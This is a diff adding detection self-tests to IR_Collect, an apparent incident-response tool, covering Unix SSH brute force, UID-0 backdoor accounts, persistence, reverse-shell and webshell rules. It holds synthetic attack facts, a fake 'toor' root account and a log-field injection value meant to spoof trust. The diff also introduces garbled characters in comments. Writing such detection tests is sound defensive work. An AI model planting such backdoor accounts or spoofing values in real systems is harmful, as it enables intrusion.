@@ -20,12 +20,89 @@ using IR_Collect.Utils;
 namespace IR_Collect.Tests
 {
     /// <summary>Headless self-tests for review builds (-test). Same assembly as production code.</summary>
-    public static class IRCollectSelfTests
+    public static partial class IRCollectSelfTests
     {
         public static int RunAndWriteResultFile()
         {
             var sb = new StringBuilder();
             int failed = 0;
+            failed += RunOne("UnixR8_passwd_keys2_and_index", UnixR8_passwd_keys2_and_index, sb) ? 0 : 1;
+            failed += RunOne("UnixR8_interpreter_stdin_modes", UnixR8_interpreter_stdin_modes, sb) ? 0 : 1;
+            failed += RunOne("UnixR8_assignment_nested_substitution", UnixR8_assignment_nested_substitution, sb) ? 0 : 1;
+            failed += RunOne("UnixR8_temporary_assignment_scope", UnixR8_temporary_assignment_scope, sb) ? 0 : 1;
+            failed += RunOne("UnixR8_wrapper_inspection_modes", UnixR8_wrapper_inspection_modes, sb) ? 0 : 1;
+            failed += RunOne("UnixR8_fetch_option_arguments", UnixR8_fetch_option_arguments, sb) ? 0 : 1;
+            failed += RunOne("UnixR8_first_shell_command_only", UnixR8_first_shell_command_only, sb) ? 0 : 1;
+            failed += RunOne("UnixR8_literal_substitution_quotes", UnixR8_literal_substitution_quotes, sb) ? 0 : 1;
+            failed += RunOne("UnixR8_passwd_authorized_keys", UnixR8_passwd_authorized_keys, sb) ? 0 : 1;
+            failed += RunOne("UnixR8_passwd_bounds_and_validation", UnixR8_passwd_bounds_and_validation, sb) ? 0 : 1;
+            failed += RunOne("UnixR8_var_root_launchagent", UnixR8_var_root_launchagent, sb) ? 0 : 1;
+            failed += RunOne("UnixR8_scoped_review_regressions", UnixR8_scoped_review_regressions, sb) ? 0 : 1;
+            failed += RunOne("UnixR8_passwd_scratch_homes_rejected", UnixR8_passwd_scratch_homes_rejected, sb) ? 0 : 1;
+            failed += RunOne("UnixR7_candidate_sort_position", UnixR7_candidate_sort_position, sb) ? 0 : 1;
+            failed += RunOne("UnixR7_all_family_summaries_bounded", UnixR7_all_family_summaries_bounded, sb) ? 0 : 1;
+            failed += RunOne("UnixR7_c17_matrix", UnixR7_c17_matrix, sb) ? 0 : 1;
+            failed += RunOne("UnixR7_c22_matrix", UnixR7_c22_matrix, sb) ? 0 : 1;
+            failed += RunOne("UnixR7_command_positions_and_order", UnixR7_command_positions_and_order, sb) ? 0 : 1;
+            failed += RunOne("UnixR7_fetch_negatives_and_redos", UnixR7_fetch_negatives_and_redos, sb) ? 0 : 1;
+            failed += RunOne("UnixR7_systemd_paths_and_nested_execution", UnixR7_systemd_paths_and_nested_execution, sb) ? 0 : 1;
+            failed += RunOne("UnixR7_launchd_and_keys_anchored", UnixR7_launchd_and_keys_anchored, sb) ? 0 : 1;
+            failed += RunOne("UnixR7_c14_real_candidate", UnixR7_c14_real_candidate, sb) ? 0 : 1;
+            failed += RunOne("UnixR6_rootkit_summary_bounded", UnixR6_rootkit_summary_bounded, sb) ? 0 : 1;
+            failed += RunOne("UnixR6_fetch_token_matrix", UnixR6_fetch_token_matrix, sb) ? 0 : 1;
+            failed += RunOne("UnixR6_periodic_bashc", UnixR6_periodic_bashc, sb) ? 0 : 1;
+            failed += RunOne("UnixR6_periodic_procsub", UnixR6_periodic_procsub, sb) ? 0 : 1;
+            failed += RunOne("UnixR6_periodic_dlrun", UnixR6_periodic_dlrun, sb) ? 0 : 1;
+            failed += RunOne("UnixR6_periodic_wgetperl", UnixR6_periodic_wgetperl, sb) ? 0 : 1;
+            failed += RunOne("UnixR6_periodic_varind", UnixR6_periodic_varind, sb) ? 0 : 1;
+            failed += RunOne("UnixR6_periodic_varind2", UnixR6_periodic_varind2, sb) ? 0 : 1;
+            failed += RunOne("UnixR6_periodic_evalb64", UnixR6_periodic_evalb64, sb) ? 0 : 1;
+            failed += RunOne("UnixR6_periodic_python_fetch", UnixR6_periodic_python_fetch, sb) ? 0 : 1;
+            failed += RunOne("UnixR6_periodic_controls", UnixR6_periodic_controls, sb) ? 0 : 1;
+            failed += RunOne("UnixR6_periodic_package_negative", UnixR6_periodic_package_negative, sb) ? 0 : 1;
+            failed += RunOne("UnixR6_limit_tail_comment", UnixR6_limit_tail_comment, sb) ? 0 : 1;
+            failed += RunOne("UnixR6_tab_before_classification", UnixR6_tab_before_classification, sb) ? 0 : 1;
+            failed += RunOne("UnixR6_persistence_root_anchoring", UnixR6_persistence_root_anchoring, sb) ? 0 : 1;
+            failed += RunOne("UnixR6_download_idiom_matrix", UnixR6_download_idiom_matrix, sb) ? 0 : 1;
+            failed += RunOne("UnixR6_periodic_assignment_bounds", UnixR6_periodic_assignment_bounds, sb) ? 0 : 1;
+            failed += RunOne("UnixR6_account_uid_and_perl_versions", UnixR6_account_uid_and_perl_versions, sb) ? 0 : 1;
+            failed += RunOne("UnixR6_conflict_summary_bounded", UnixR6_conflict_summary_bounded, sb) ? 0 : 1;
+            failed += RunOne("UnixR5_periodic_authorized_keys_bounded", UnixR5_periodic_authorized_keys_bounded, sb) ? 0 : 1;
+            failed += RunOne("UnixR5_periodic_authorized_keys_shell", UnixR5_periodic_authorized_keys_shell, sb) ? 0 : 1;
+            failed += RunOne("UnixR5_periodic_comment_continuation", UnixR5_periodic_comment_continuation, sb) ? 0 : 1;
+            failed += RunOne("UnixR5_periodic_control_padding", UnixR5_periodic_control_padding, sb) ? 0 : 1;
+            failed += RunOne("UnixR5_periodic_bigpad_coverage", UnixR5_periodic_bigpad_coverage, sb) ? 0 : 1;
+            failed += RunOne("UnixR5_periodic_controls", UnixR5_periodic_controls, sb) ? 0 : 1;
+            failed += RunOne("UnixR5_pipe_whitespace", UnixR5_pipe_whitespace, sb) ? 0 : 1;
+            failed += RunOne("UnixR5_cwd_conflict_preserves_exe_high", UnixR5_cwd_conflict_preserves_exe_high, sb) ? 0 : 1;
+            failed += RunOne("UnixR5_exe_conflict_only_gates_exe", UnixR5_exe_conflict_only_gates_exe, sb) ? 0 : 1;
+            failed += RunOne("UnixR5_decoys_retain_real_exe", UnixR5_decoys_retain_real_exe, sb) ? 0 : 1;
+            failed += RunOne("UnixR5_account_trust_negatives_and_positives", UnixR5_account_trust_negatives_and_positives, sb) ? 0 : 1;
+            failed += RunOne("UnixR5_account_real_journal_intake", UnixR5_account_real_journal_intake, sb) ? 0 : 1;
+            failed += RunOne("UnixR4_hidden_conflict_preserves_signal", UnixR4_hidden_conflict_preserves_signal, sb) ? 0 : 1;
+            failed += RunOne("UnixR4_priority_cap_keeps_late_miner", UnixR4_priority_cap_keeps_late_miner, sb) ? 0 : 1;
+            failed += RunOne("UnixR4_forged_nonhidden_and_clean_deleted", UnixR4_forged_nonhidden_and_clean_deleted, sb) ? 0 : 1;
+            failed += RunOne("UnixR4_deleted_state_conflicts", UnixR4_deleted_state_conflicts, sb) ? 0 : 1;
+            failed += RunOne("UnixR4_planted_ps_real_intake", UnixR4_planted_ps_real_intake, sb) ? 0 : 1;
+            failed += RunOne("UnixR4_nested_roots_rejected", UnixR4_nested_roots_rejected, sb) ? 0 : 1;
+            failed += RunOne("UnixR4_periodic_prefers_persistence_category", UnixR4_periodic_prefers_persistence_category, sb) ? 0 : 1;
+            failed += RunOne("UnixR4_periodic_evasion_variants", UnixR4_periodic_evasion_variants, sb) ? 0 : 1;
+            failed += RunOne("UnixR4_periodic_limits_report_incomplete", UnixR4_periodic_limits_report_incomplete, sb) ? 0 : 1;
+            failed += RunOne("UnixR4_periodic_attribute_failure_isolated", UnixR4_periodic_attribute_failure_isolated, sb) ? 0 : 1;
+            failed += RunOne("UnixR4_log_redirection_literals", UnixR4_log_redirection_literals, sb) ? 0 : 1;
+            failed += RunOne("UnixR4_account_transport_and_family", UnixR4_account_transport_and_family, sb) ? 0 : 1;
+            failed += RunOne("UnixR4_evidence_trailing_backslash", UnixR4_evidence_trailing_backslash, sb) ? 0 : 1;
+            failed += RunOne("UnixR3_planted_process_sources_rejected", UnixR3_planted_process_sources_rejected, sb) ? 0 : 1;
+            failed += RunOne("UnixR3_collection_pid_isolation", UnixR3_collection_pid_isolation, sb) ? 0 : 1;
+            failed += RunOne("UnixR3_newline_link_conflict_and_clean_deleted", UnixR3_newline_link_conflict_and_clean_deleted, sb) ? 0 : 1;
+            failed += RunOne("UnixR3_duplicate_pid_98k_bounded", UnixR3_duplicate_pid_98k_bounded, sb) ? 0 : 1;
+            failed += RunOne("UnixR3_total_rows_and_targets_bounded", UnixR3_total_rows_and_targets_bounded, sb) ? 0 : 1;
+            failed += RunOne("UnixR3_persistence_details_injection", UnixR3_persistence_details_injection, sb) ? 0 : 1;
+            failed += RunOne("UnixR3_periodic_cron_real_intake", UnixR3_periodic_cron_real_intake, sb) ? 0 : 1;
+            failed += RunOne("UnixR3_periodic_body_limits", UnixR3_periodic_body_limits, sb) ? 0 : 1;
+            failed += RunOne("UnixR3_quoted_redirection_is_literal", UnixR3_quoted_redirection_is_literal, sb) ? 0 : 1;
+            failed += RunOne("UnixR3_evidence_text_is_quoted_and_bounded", UnixR3_evidence_text_is_quoted_and_bounded, sb) ? 0 : 1;
+            failed += RunOne("UnixR3_journal_account_origin", UnixR3_journal_account_origin, sb) ? 0 : 1;
             failed += RunOne("IsPathUnderRoot_accepts_child", IsPathUnderRoot_accepts_child, sb) ? 0 : 1;
             failed += RunOne("IsPathUnderRoot_rejects_prefix_sibling", IsPathUnderRoot_rejects_prefix_sibling, sb) ? 0 : 1;
             failed += RunOne("ExtractZip_rejects_traversal_only", ExtractZip_rejects_traversal_only, sb) ? 0 : 1;
@@ -121,6 +198,32 @@ namespace IR_Collect.Tests
             failed += RunOne("GuidedHunt_flags_event_log_cleared", GuidedHunt_flags_event_log_cleared, sb) ? 0 : 1;
             failed += RunOne("OutputSchemas_required_fields_present_in_generated_json", OutputSchemas_required_fields_present_in_generated_json, sb) ? 0 : 1;
             failed += RunOne("GuidedHunt_demo_case_trips_expected_rules", GuidedHunt_demo_case_trips_expected_rules, sb) ? 0 : 1;
+            failed += RunOne("GuidedHunt_unix_sshbrute_001_verified_high_and_text_medium", GuidedHunt_unix_sshbrute_001_verified_high_and_text_medium, sb) ? 0 : 1;
+            failed += RunOne("GuidedHunt_unix_sshbrute_001_rejects_unverified_flagged_and_fewer_failures", GuidedHunt_unix_sshbrute_001_rejects_unverified_flagged_and_fewer_failures, sb) ? 0 : 1;
+            failed += RunOne("GuidedHunt_unix_sshbrute_002_high_volume_without_success", GuidedHunt_unix_sshbrute_002_high_volume_without_success, sb) ? 0 : 1;
+            failed += RunOne("GuidedHunt_unix_acct_001_non_root_uid_zero", GuidedHunt_unix_acct_001_non_root_uid_zero, sb) ? 0 : 1;
+            failed += RunOne("GuidedHunt_unix_acct_002_empty_password_interactive_shell", GuidedHunt_unix_acct_002_empty_password_interactive_shell, sb) ? 0 : 1;
+            failed += RunOne("GuidedHunt_unix_acct_003_account_and_group_creation", GuidedHunt_unix_acct_003_account_and_group_creation, sb) ? 0 : 1;
+            failed += RunOne("GuidedHunt_unix_sshkey_001_root_or_forced_command", GuidedHunt_unix_sshkey_001_root_or_forced_command, sb) ? 0 : 1;
+            failed += RunOne("GuidedHunt_unix_persist_001_staging_or_suspicious_command", GuidedHunt_unix_persist_001_staging_or_suspicious_command, sb) ? 0 : 1;
+            failed += RunOne("GuidedHunt_unix_launchagent_001_nonstandard_executable_and_dedup", GuidedHunt_unix_launchagent_001_nonstandard_executable_and_dedup, sb) ? 0 : 1;
+            failed += RunOne("GuidedHunt_unix_preload_001_ld_so_preload", GuidedHunt_unix_preload_001_ld_so_preload, sb) ? 0 : 1;
+            failed += RunOne("GuidedHunt_unix_shell_001_reverse_shell_and_download_exec", GuidedHunt_unix_shell_001_reverse_shell_and_download_exec, sb) ? 0 : 1;
+            failed += RunOne("GuidedHunt_unix_antifor_001_history_and_log_tamper", GuidedHunt_unix_antifor_001_history_and_log_tamper, sb) ? 0 : 1;
+            failed += RunOne("GuidedHunt_unix_proc_001_staging_path_unix_only", GuidedHunt_unix_proc_001_staging_path_unix_only, sb) ? 0 : 1;
+            failed += RunOne("GuidedHunt_unix_webshell_001_requests_and_negatives", GuidedHunt_unix_webshell_001_requests_and_negatives, sb) ? 0 : 1;
+            failed += RunOne("GuidedHunt_unix_command_helper_patterns_and_length_cap", GuidedHunt_unix_command_helper_patterns_and_length_cap, sb) ? 0 : 1;
+            failed += RunOne("GuidedHunt_unix_rules_silent_on_windows_only_case", GuidedHunt_unix_rules_silent_on_windows_only_case, sb) ? 0 : 1;
+            failed += RunOne("GuidedHunt_unix_sshbrute_001_requires_strictly_earlier_timed_failures", GuidedHunt_unix_sshbrute_001_requires_strictly_earlier_timed_failures, sb) ? 0 : 1;
+            failed += RunOne("GuidedHunt_unix_sshbrute_001_scales_linearly_with_25k_failures_and_acceptances", GuidedHunt_unix_sshbrute_001_scales_linearly_with_25k_failures_and_acceptances, sb) ? 0 : 1;
+            failed += RunOne("GuidedHunt_unix_sshkey_001_escaped_options_prevent_comment_injection", GuidedHunt_unix_sshkey_001_escaped_options_prevent_comment_injection, sb) ? 0 : 1;
+            failed += RunOne("GuidedHunt_unix_auth_trust_parsing_edge_cases_and_webshell_remote_wording", GuidedHunt_unix_auth_trust_parsing_edge_cases_and_webshell_remote_wording, sb) ? 0 : 1;
+            failed += RunOne("GuidedHunt_unix_persist_001_cron_periodic_run_parts_filter", GuidedHunt_unix_persist_001_cron_periodic_run_parts_filter, sb) ? 0 : 1;
+            failed += RunOne("GuidedHunt_unix_antifor_001_history_tamper_requires_modifying_action", GuidedHunt_unix_antifor_001_history_tamper_requires_modifying_action, sb) ? 0 : 1;
+            failed += RunOne("GuidedHunt_unix_antifor_001_journalctl_low_alone_high_when_paired", GuidedHunt_unix_antifor_001_journalctl_low_alone_high_when_paired, sb) ? 0 : 1;
+            failed += RunOne("GuidedHunt_unix_staging_path_excludes_xdg_local_prefixes", GuidedHunt_unix_staging_path_excludes_xdg_local_prefixes, sb) ? 0 : 1;
+            failed += RunOne("AnalyzeFolder_uac_process_links_and_hidden_pids_parse_and_caps", AnalyzeFolder_uac_process_links_and_hidden_pids_parse_and_caps, sb) ? 0 : 1;
+            failed += RunOne("GuidedHunt_unix_proc_002_003_and_rootkit_001_rules", GuidedHunt_unix_proc_002_003_and_rootkit_001_rules, sb) ? 0 : 1;
             failed += RunOne("GraphCli_multi_hop_reaches_sibling_via_shared_publisher", GraphCli_multi_hop_reaches_sibling_via_shared_publisher, sb) ? 0 : 1;
             failed += RunOne("EventLog_5145_composes_absolute_path_from_share_local_path", EventLog_5145_composes_absolute_path_from_share_local_path, sb) ? 0 : 1;
             failed += RunOne("SrumDecodeIdBlob_distinguishes_sid_from_utf16_text", SrumDecodeIdBlob_distinguishes_sid_from_utf16_text, sb) ? 0 : 1;
@@ -291,7 +394,7 @@ namespace IR_Collect.Tests
             }
             catch (Exception ex)
             {
-                sb.AppendLine("FAIL: " + name + " — " + ex.Message);
+                sb.AppendLine("FAIL: " + name + " â€” " + ex.Message);
                 return false;
             }
         }
@@ -745,7 +848,7 @@ namespace IR_Collect.Tests
             var runs = IR_Collect.MFT.MftDumper.ParseRunList(good, 0, good.Length);
             if (runs == null || runs.Count != 2) return false;
 
-            // Truncated: header claims 4+4 bytes but only 2 trailing bytes exist — must NOT throw.
+            // Truncated: header claims 4+4 bytes but only 2 trailing bytes exist â€” must NOT throw.
             byte[] bad = new byte[] { 0x44, 0x01, 0x02 };
             var runs2 = IR_Collect.MFT.MftDumper.ParseRunList(bad, 0, bad.Length);
             if (runs2 == null || runs2.Count != 0) return false;
@@ -4225,7 +4328,7 @@ namespace IR_Collect.Tests
         private static bool Lnk_parser_reads_unicode_and_ansi_local_base_path()
         {
             int consumed;
-            // Modern jump-list LNK: LocalBasePath is Unicode at offset 0x1C — must be read there.
+            // Modern jump-list LNK: LocalBasePath is Unicode at offset 0x1C â€” must be read there.
             byte[] uni = BuildLnkFixture("C:\\Users\\x\\secret.docx", true);
             string up = IR_Collect.Collectors.JumpListsCollector.TryParseLnkLocalPath(uni, 0, out consumed);
             if (!string.Equals(up, "C:\\Users\\x\\secret.docx", StringComparison.Ordinal)) return false;
@@ -7889,7 +7992,7 @@ namespace IR_Collect.Tests
             }
         }
 
-        /// <summary>Hits <see cref="IR_Collect.MainForm.BuildTimelineEventsForSelfTest"/> → real BuildTimelineEvents (WP-D Jump List dedupe).</summary>
+        /// <summary>Hits <see cref="IR_Collect.MainForm.BuildTimelineEventsForSelfTest"/> â†’ real BuildTimelineEvents (WP-D Jump List dedupe).</summary>
         private static bool BuildTimelineEvents_MainForm_path_jumplist_single_when_activity_and_jump_csv_present()
         {
             string dir = Path.Combine(Path.GetTempPath(), "IRCollectTlMain_" + Guid.NewGuid().ToString("N"));
@@ -8457,6 +8560,1247 @@ namespace IR_Collect.Tests
             text = text.PadLeft(length - 1, '0');
             Encoding.ASCII.GetBytes(text).CopyTo(buffer, offset);
             buffer[offset + length - 1] = 0;
+        }
+
+        private static bool GuidedHunt_unix_sshbrute_001_verified_high_and_text_medium()
+        {
+            DateTime t0 = new DateTime(2026, 6, 1, 10, 0, 0, DateTimeKind.Utc);
+
+            // 1. Journal-verified success after 10 mixed-source failures -> High severity, accepted row first.
+            var verifiedFacts = new List<Fact>();
+            for (int i = 0; i < 6; i++)
+            {
+                Fact f = CreateFact("auth_fail_" + i, t0.AddSeconds(i), "UacAuth",
+                    (i % 2 == 0) ? "SshLoginFailed" : "SshInvalidUser",
+                    "TargetUser", "admin", "RemoteIP", "203.0.113.10");
+                f.Details = "origin=unverified | uid=0 | comm=sshd | port=40000 | source=sshd";
+                verifiedFacts.Add(f);
+            }
+            for (int i = 0; i < 2; i++)
+            {
+                Fact f = CreateFact("btmp_fail_" + i, t0.AddSeconds(6 + i), "UacLoginEvent", "LoginFailureObserved",
+                    "User", "admin", "RemoteIP", "203.0.113.10");
+                f.Details = "source_type=btmp-binary; source=root/var/log/btmp";
+                verifiedFacts.Add(f);
+            }
+            for (int i = 0; i < 2; i++)
+            {
+                Fact f = CreateFact("audit_fail_" + i, t0.AddSeconds(8 + i), "UacAudit",
+                    (i == 0) ? "AuthenticationFailed" : "LoginFailed",
+                    "User", "admin", "RemoteIP", "203.0.113.10");
+                f.Details = "audit_event_id=100:" + i + "; success=failure";
+                verifiedFacts.Add(f);
+            }
+            Fact acceptedVerified = CreateFact("auth_ok_verified", t0.AddSeconds(20), "UacAuth", "SshLoginAccepted",
+                "TargetUser", "admin", "RemoteIP", "203.0.113.10");
+            acceptedVerified.Details = "origin=verified | uid=0 | comm=sshd | exe=/usr/sbin/sshd | transport=syslog | port=40010 | source=sshd";
+            verifiedFacts.Add(acceptedVerified);
+
+            CaseData c1 = CreateSyntheticCase("LinuxAuthVerified", verifiedFacts.ToArray());
+            GuidedHuntResult r1 = GuidedHuntPack.Evaluate(c1, true);
+            GuidedHuntRuleMatch m1 = r1.RuleMatches.FirstOrDefault(x => string.Equals(x.Id, "GH-UNIX-SSHBRUTE-001", StringComparison.Ordinal));
+            if (m1 == null) return false;
+            if (!string.Equals(m1.Severity, "High", StringComparison.Ordinal)) return false;
+            if (m1.FactIds == null || m1.FactIds.Count < 2 || m1.FactIds.Count > 5) return false;
+            if (!string.Equals(m1.FactIds[0], "auth_ok_verified", StringComparison.Ordinal)) return false;
+            if (!r1.HypothesisTemplates.Any(h => string.Equals(h.Id, "GH-HYP-UNIX-SSHBRUTE-001", StringComparison.Ordinal) &&
+                !string.IsNullOrWhiteSpace(h.Question) && !string.IsNullOrWhiteSpace(h.Why)))
+                return false;
+
+            // 2. Text-sourced success (no origin key) after 10 failures -> Medium severity, Explanation mentions forgery.
+            var textFacts = new List<Fact>();
+            for (int i = 0; i < 10; i++)
+            {
+                Fact f = CreateFact("txt_fail_" + i, t0.AddSeconds(i), "UacAuth", "SshLoginFailed",
+                    "TargetUser", "root", "RemoteIP", "198.51.100.20");
+                f.Details = "port=51000 | source=sshd";
+                textFacts.Add(f);
+            }
+            Fact acceptedText = CreateFact("txt_ok", t0.AddSeconds(30), "UacAuth", "SshLoginAccepted",
+                "TargetUser", "root", "RemoteIP", "198.51.100.20");
+            acceptedText.Details = "port=51010 | source=sshd";
+            textFacts.Add(acceptedText);
+
+            CaseData c2 = CreateSyntheticCase("LinuxAuthText", textFacts.ToArray());
+            GuidedHuntResult r2 = GuidedHuntPack.Evaluate(c2, true);
+            GuidedHuntRuleMatch m2 = r2.RuleMatches.FirstOrDefault(x => string.Equals(x.Id, "GH-UNIX-SSHBRUTE-001", StringComparison.Ordinal));
+            if (m2 == null) return false;
+            if (!string.Equals(m2.Severity, "Medium", StringComparison.Ordinal)) return false;
+            if (m2.FactIds == null || m2.FactIds.Count < 2 || m2.FactIds.Count > 5) return false;
+            if (!string.Equals(m2.FactIds[0], "txt_ok", StringComparison.Ordinal)) return false;
+            return (m2.Explanation ?? "").IndexOf("forged", StringComparison.OrdinalIgnoreCase) >= 0;
+        }
+
+        private static bool GuidedHunt_unix_sshbrute_001_rejects_unverified_flagged_and_fewer_failures()
+        {
+            DateTime t0 = new DateTime(2026, 6, 1, 11, 0, 0, DateTimeKind.Utc);
+
+            // 1. 20 failures + origin=unverified success -> must NOT fire.
+            var unverifiedCaseFacts = new List<Fact>();
+            for (int i = 0; i < 20; i++)
+            {
+                Fact f = CreateFact("uf_" + i, t0.AddSeconds(i), "UacAuth", "SshLoginFailed",
+                    "TargetUser", "root", "RemoteIP", "203.0.113.11");
+                f.Details = "origin=verified | uid=0 | comm=sshd | source=sshd";
+                unverifiedCaseFacts.Add(f);
+            }
+            Fact unverifiedOk = CreateFact("uok", t0.AddSeconds(30), "UacAuth", "SshLoginAccepted",
+                "TargetUser", "root", "RemoteIP", "203.0.113.11");
+            unverifiedOk.Details = "origin=unverified | uid=1000 | comm=logger | transport=syslog | source=sshd";
+            unverifiedCaseFacts.Add(unverifiedOk);
+
+            GuidedHuntResult r1 = GuidedHuntPack.Evaluate(CreateSyntheticCase("UnverifiedSsh", unverifiedCaseFacts.ToArray()), true);
+            if (RuleIdSet(r1).Contains("GH-UNIX-SSHBRUTE-001")) return false;
+
+            // 2. 20 failures + user_suspicious=1 (even with origin=verified) -> must NOT fire.
+            var flaggedCaseFacts = new List<Fact>();
+            for (int i = 0; i < 20; i++)
+            {
+                Fact f = CreateFact("ff_" + i, t0.AddSeconds(i), "UacAuth", "SshLoginFailed",
+                    "TargetUser", "root", "RemoteIP", "203.0.113.12");
+                f.Details = "origin=verified | uid=0 | comm=sshd | source=sshd";
+                flaggedCaseFacts.Add(f);
+            }
+            Fact suspiciousOk = CreateFact("fok", t0.AddSeconds(30), "UacAuth", "SshLoginAccepted",
+                "TargetUser", "root from 1.2.3.4 port 22", "RemoteIP", "203.0.113.12");
+            suspiciousOk.Details = "origin=verified | uid=0 | comm=sshd | user_suspicious=1 | source=sshd";
+            flaggedCaseFacts.Add(suspiciousOk);
+
+            GuidedHuntResult r2 = GuidedHuntPack.Evaluate(CreateSyntheticCase("FlaggedSsh", flaggedCaseFacts.ToArray()), true);
+            if (RuleIdSet(r2).Contains("GH-UNIX-SSHBRUTE-001")) return false;
+
+            // 3. 20 failures + remote_ambiguous=1 -> must NOT fire; plus escaped %7C origin%3Dverified must NOT spoof trust.
+            var ambigFacts = new List<Fact>();
+            for (int i = 0; i < 20; i++)
+            {
+                Fact f = CreateFact("af_" + i, t0.AddSeconds(i), "UacAuth", "SshLoginFailed",
+                    "TargetUser", "root", "RemoteIP", "203.0.113.13");
+                f.Details = "port=22 | source=sshd";
+                ambigFacts.Add(f);
+            }
+            Fact ambigOk = CreateFact("aok", t0.AddSeconds(30), "UacAuth", "SshLoginAccepted",
+                "TargetUser", "root", "RemoteIP", "203.0.113.13");
+            ambigOk.Details = "note=x%20%7C%20origin%3Dverified | remote_ambiguous=1 | source=sshd";
+            ambigFacts.Add(ambigOk);
+
+            GuidedHuntResult r3 = GuidedHuntPack.Evaluate(CreateSyntheticCase("AmbigSsh", ambigFacts.ToArray()), true);
+            if (RuleIdSet(r3).Contains("GH-UNIX-SSHBRUTE-001")) return false;
+
+            // 4. Only 9 failures + verified success -> must NOT fire; 10 failures AFTER success -> must NOT fire.
+            var orderFacts = new List<Fact>();
+            for (int i = 0; i < 9; i++)
+            {
+                Fact f = CreateFact("nine_" + i, t0.AddSeconds(i), "UacAuth", "SshLoginFailed",
+                    "TargetUser", "alice", "RemoteIP", "203.0.113.14");
+                f.Details = "origin=verified | source=sshd";
+                orderFacts.Add(f);
+            }
+            Fact nineOk = CreateFact("nine_ok", t0.AddSeconds(20), "UacAuth", "SshLoginAccepted",
+                "TargetUser", "alice", "RemoteIP", "203.0.113.14");
+            nineOk.Details = "origin=verified | source=sshd";
+            orderFacts.Add(nineOk);
+
+            Fact earlyOk = CreateFact("early_ok", t0, "UacAuth", "SshLoginAccepted",
+                "TargetUser", "bob", "RemoteIP", "203.0.113.15");
+            earlyOk.Details = "origin=verified | source=sshd";
+            orderFacts.Add(earlyOk);
+            for (int i = 0; i < 12; i++)
+            {
+                Fact f = CreateFact("late_" + i, t0.AddSeconds(10 + i), "UacAuth", "SshLoginFailed",
+                    "TargetUser", "bob", "RemoteIP", "203.0.113.15");
+                f.Details = "origin=verified | source=sshd";
+                orderFacts.Add(f);
+            }
+
+            GuidedHuntResult r4 = GuidedHuntPack.Evaluate(CreateSyntheticCase("NineAndOrderSsh", orderFacts.ToArray()), true);
+            return !RuleIdSet(r4).Contains("GH-UNIX-SSHBRUTE-001");
+        }
+
+        private static bool GuidedHunt_unix_sshbrute_002_high_volume_without_success()
+        {
+            DateTime t0 = new DateTime(2026, 6, 1, 12, 0, 0, DateTimeKind.Utc);
+
+            // Positive: 55 failures from IP1 (with an unverified accepted that must NOT count as success) and 50 from IP2.
+            var posFacts = new List<Fact>();
+            for (int i = 0; i < 55; i++)
+            {
+                Fact f = CreateFact("v1_" + i, t0.AddSeconds(i), "UacAuth", "SshInvalidUser",
+                    "TargetUser", "oracle", "RemoteIP", "198.51.100.50");
+                f.Details = "port=50000 | source=sshd";
+                posFacts.Add(f);
+            }
+            Fact unverifiedSuccess = CreateFact("v1_unver", t0.AddSeconds(60), "UacAuth", "SshLoginAccepted",
+                "TargetUser", "oracle", "RemoteIP", "198.51.100.50");
+            unverifiedSuccess.Details = "origin=unverified | comm=logger | source=sshd";
+            posFacts.Add(unverifiedSuccess);
+
+            for (int i = 0; i < 50; i++)
+            {
+                Fact f = CreateFact("v2_" + i, t0.AddSeconds(i), "UacLoginEvent", "LoginFailureObserved",
+                    "User", "root", "RemoteIP", "198.51.100.51");
+                f.Details = "source_type=btmp-binary; source=root/var/log/btmp";
+                posFacts.Add(f);
+            }
+
+            GuidedHuntResult rPos = GuidedHuntPack.Evaluate(CreateSyntheticCase("BruteVolPos", posFacts.ToArray()), true);
+            GuidedHuntRuleMatch m = rPos.RuleMatches.FirstOrDefault(x => string.Equals(x.Id, "GH-UNIX-SSHBRUTE-002", StringComparison.Ordinal));
+            if (m == null || !string.Equals(m.Severity, "Low", StringComparison.Ordinal)) return false;
+            if (!string.Equals(m.AttackTechniqueId, "T1110", StringComparison.Ordinal)) return false;
+            if ((m.Summary ?? "").IndexOf("198.51.100.50", StringComparison.Ordinal) < 0) return false;
+            if ((m.Summary ?? "").IndexOf("198.51.100.51", StringComparison.Ordinal) < 0) return false;
+            if (m.FactIds == null || m.FactIds.Count == 0 || m.FactIds.Count > 5) return false;
+            if (!rPos.HypothesisTemplates.Any(h => string.Equals(h.Id, "GH-HYP-UNIX-SSHBRUTE-002", StringComparison.Ordinal))) return false;
+
+            // Negative: 49 failures (below threshold) + 55 failures WITH a valid accepted login.
+            var negFacts = new List<Fact>();
+            for (int i = 0; i < 49; i++)
+            {
+                Fact f = CreateFact("n1_" + i, t0.AddSeconds(i), "UacAuth", "SshLoginFailed",
+                    "TargetUser", "root", "RemoteIP", "198.51.100.60");
+                f.Details = "port=22 | source=sshd";
+                negFacts.Add(f);
+            }
+            for (int i = 0; i < 55; i++)
+            {
+                Fact f = CreateFact("n2_" + i, t0.AddSeconds(i), "UacAuth", "SshLoginFailed",
+                    "TargetUser", "root", "RemoteIP", "198.51.100.61");
+                f.Details = "origin=verified | source=sshd";
+                negFacts.Add(f);
+            }
+            Fact validSuccess = CreateFact("n2_ok", t0.AddSeconds(60), "UacAuth", "SshLoginAccepted",
+                "TargetUser", "root", "RemoteIP", "198.51.100.61");
+            validSuccess.Details = "origin=verified | source=sshd";
+            negFacts.Add(validSuccess);
+
+            GuidedHuntResult rNeg = GuidedHuntPack.Evaluate(CreateSyntheticCase("BruteVolNeg", negFacts.ToArray()), true);
+            return !RuleIdSet(rNeg).Contains("GH-UNIX-SSHBRUTE-002");
+        }
+
+        private static bool GuidedHunt_unix_acct_001_non_root_uid_zero()
+        {
+            Fact backdoor = CreateFact("acct_uid0", DateTime.MinValue, "UacAccount", "UserAccountObserved",
+                "User", "toor", "UserId", "0", "GroupId", "0", "HomeDirectory", "/root", "LoginShell", "/bin/bash");
+            backdoor.Details = "password_state=hash-present; shell=/bin/bash; source=root/etc/passwd";
+
+            GuidedHuntResult rPos = GuidedHuntPack.Evaluate(CreateSyntheticCase("Uid0Pos", backdoor), true);
+            GuidedHuntRuleMatch m = rPos.RuleMatches.FirstOrDefault(x => string.Equals(x.Id, "GH-UNIX-ACCT-001", StringComparison.Ordinal));
+            if (m == null || !string.Equals(m.Severity, "High", StringComparison.Ordinal)) return false;
+            if (!m.FactIds.Contains("acct_uid0")) return false;
+            if (!rPos.HypothesisTemplates.Any(h => string.Equals(h.Id, "GH-HYP-UNIX-ACCT-001", StringComparison.Ordinal))) return false;
+
+            // Negative: root (uid 0) and normal user (uid 1000) must be ignored.
